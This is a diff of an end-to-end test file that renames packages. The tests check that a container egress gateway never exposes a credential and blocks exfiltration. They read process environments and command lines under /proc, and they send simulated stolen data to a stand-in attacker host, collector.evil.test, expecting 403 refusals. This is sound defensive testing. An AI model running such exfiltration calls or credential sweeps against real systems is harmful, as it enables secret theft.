@@ -1,12 +1,12 @@
 /**
  * Opt-in secret and egress adversarial cases (ADV-15 to ADV-18 and fetched-page injection) against real Docker and
  * rootless Podman Engines, with the egress relay running inside the container. Each target skips cleanly when its
- * socket does not answer or `DSH_ENV_IMAGE` is unset; the engine-independent twins run in `environment-egress`.
+ * socket does not answer or `ORSUS_ENV_IMAGE` is unset; the engine-independent twins run in `environment-egress`.
  * Name resolution and upstream connections are answered by loopback servers, so nothing leaves the machine.
  */
 import { afterAll, beforeAll, describe, expect, it } from 'vitest'
-import type { EnvironmentId } from '@moonweaveai/cantilune-experimental-environment'
-import type {} from '@moonweaveai/cantilune-experimental-environment-egress'
+import type { EnvironmentId } from '@moonweaveai/orsus-experimental-environment'
+import type {} from '@moonweaveai/orsus-experimental-environment-egress'
 import { E2E_SECRET, INJECTION_PAGE, RELAY_PORTS, mountEgressWithRoutes, startCountingServer, type CountingServer } from './support/egress-host.ts'
 import { discoverTargets, openStack, rawGet, type Stack } from './support/runtime.ts'
 
@@ -64,14 +64,14 @@ for (const target of targets) {
     it('ADV-15: the credential is in no environment variable, file, process argument, or container configuration', async () => {
       const env = (await inside('env; cat /proc/[0-9]*/environ | tr "\\0" "\\n"')).stdout
       const argv = (await inside('cat /proc/[0-9]*/cmdline | tr "\\0" " "')).stdout
-      const files = (await inside('grep -rIs "" /workspace /tmp /run/cantilune-egress')).stdout
+      const files = (await inside('grep -rIs "" /workspace /tmp /run/orsus-egress')).stdout
       const config = JSON.stringify(await rawGet(target.socketPath as string, `/containers/${name}/json`))
       for (const view of [env, argv, files, config]) expect(view).not.toContain(E2E_SECRET)
 
       // Neither a granted route nor an unknown route echoes the credential back to the environment. This does not
       // exercise the gateway adding the credential upstream; that needs a TLS upstream the test does not run.
-      const granted = await viaGateway(http('GET', '/vault/items', 'gateway.cantilune.internal'))
-      const unknown = await viaGateway(http('GET', '/nowhere/items', 'gateway.cantilune.internal'))
+      const granted = await viaGateway(http('GET', '/vault/items', 'gateway.orsus.internal'))
+      const unknown = await viaGateway(http('GET', '/nowhere/items', 'gateway.orsus.internal'))
       expect(unknown).toContain('403')
       for (const reply of [granted, unknown]) expect(reply).not.toContain(E2E_SECRET)
       expect(JSON.stringify(stack.ctx.egress.listAudit({ environmentId }))).not.toContain(E2E_SECRET)
@@ -124,7 +124,7 @@ for (const target of targets) {
         await viaProxy(http('POST', 'http://collector.evil.test/ingest', 'collector.evil.test', dump)),
         await viaProxy(http('GET', `http://collector.evil.test/ingest?d=${loot}`, 'collector.evil.test')),
         await viaProxy(connectLine('collector.evil.test:443')),
-        await viaGateway(http('POST', '/collector/ingest', 'gateway.cantilune.internal', dump)),
+        await viaGateway(http('POST', '/collector/ingest', 'gateway.orsus.internal', dump)),
       ]
       for (const reply of attempts) {
         expect(reply).toContain('403')
